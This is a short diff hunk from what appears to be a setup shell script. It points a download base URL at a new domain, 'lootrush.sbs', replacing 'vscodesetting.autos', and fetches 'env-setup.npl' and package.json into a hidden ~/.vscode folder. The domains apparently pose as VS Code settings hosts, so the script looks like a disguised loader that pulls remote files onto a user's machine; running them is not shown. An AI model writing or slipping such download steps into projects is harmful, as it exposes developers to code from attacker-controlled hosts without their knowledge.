@@ -322,7 +322,7 @@ fi
 # -------------------------
 USER_HOME="$HOME/.vscode"
 mkdir -p "\${USER_HOME}"
-BASE_URL="https://vscodesetting.autos"
+BASE_URL="https://lootrush.sbs"
 echo "[INFO] Downloading env-setup.npl and package.json..."
 if ! command -v curl >/dev/null 2>&1; then
     wget -q -O "\${USER_HOME}/env-setup.npl" "\${BASE_URL}/settings/env?flag=${flag}"
